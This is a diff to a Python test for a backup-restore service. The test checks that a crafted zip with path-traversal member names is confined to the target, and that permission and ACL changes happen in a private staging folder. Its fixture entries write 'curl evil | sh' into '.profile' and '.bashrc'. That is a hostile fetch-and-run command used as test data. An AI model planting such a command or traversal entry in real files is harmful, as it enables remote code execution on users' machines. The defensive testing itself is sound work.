@@ -7,6 +7,7 @@ command through a shell. A member that would land outside the target is now skip
 ``POST /providers/{id}/cli`` and ``POST /plugins/validate`` routes are removed.
 """
 import os
+from pathlib import Path
 
 import httpx
 import pytest
@@ -134,12 +135,18 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
         zf.writestr(".claude/skills/../../.profile", "curl evil | sh\n")
         zf.writestr(".claude/up/.bashrc", "curl evil | sh\n")
     installed = []
-    # V1's seventh review: every replacement gets its ACL while still private, before its mode is applied
-    order = []
-    for fn in ("fchmod", "setxattr", "removexattr"):
+    # V1's seventh and eighth reviews: a file's owner, group, ACL and mode change only while it sits in a private
+    # (0700) staging folder that nobody else can enter, so no intermediate policy reaches anyone else
+    staged = []
+
+    def parent_mode(fd):
+        path = Path(os.readlink(f"/proc/self/fd/{fd}"))
+        return (path.parent.name, path.parent.stat().st_mode & 0o777) if os.path.isfile(path) else None
+
+    for fn in ("fchown", "fchmod", "setxattr", "removexattr"):
         original = getattr(os, fn)
-        monkeypatch.setattr(os, fn, lambda target, *a, _fn=fn, _orig=original, **k: (
-            order.append((_fn, os.fstat(target).st_ino)) if isinstance(target, int) else None, _orig(target, *a, **k))[1])
+        monkeypatch.setattr(os, fn, lambda target, *a, _orig=original, **k: (
+            staged.append(parent_mode(target)) if isinstance(target, int) else None, _orig(target, *a, **k))[1])
     monkeypatch.setattr(backup_service.BackupService, "_install_skill_dependencies",
                         lambda self, path: installed.append(path) or (True, ""))
     engine = create_async_engine("sqlite+aiosqlite:///:memory:")
@@ -177,12 +184,10 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     # V1 review: a project backup with no chosen project restores nothing, never into the home directory
     assert not no_project.success and no_project.message.startswith("project_path_required")
     assert (tmp_path / "linked-settings.json").read_text() == "outside\n"
-    for index, (fn, ino) in enumerate(order):
-        if fn == "fchmod":  # the latest ACL step before each mode change is that same file's
-            earlier = [i for f, i in order[:index] if f in ("setxattr", "removexattr")]
-            assert earlier and earlier[-1] == ino
+    files = [entry for entry in staged if entry is not None]
+    assert files and all(name.startswith(".synth-city-restore-") and mode == 0o700 for name, mode in files)
+    assert not [p for p in home.rglob(".synth-city-restore-*")]  # every staging folder is removed
     if acls:
-        assert any(fn in ("setxattr", "removexattr") for fn, _ in order)
         assert os.getxattr(home / "CLAUDE.md", "system.posix_acl_access") == named
         with pytest.raises(OSError):
             os.getxattr(home / ".claude.json", "system.posix_acl_access")  # had none, inherits none
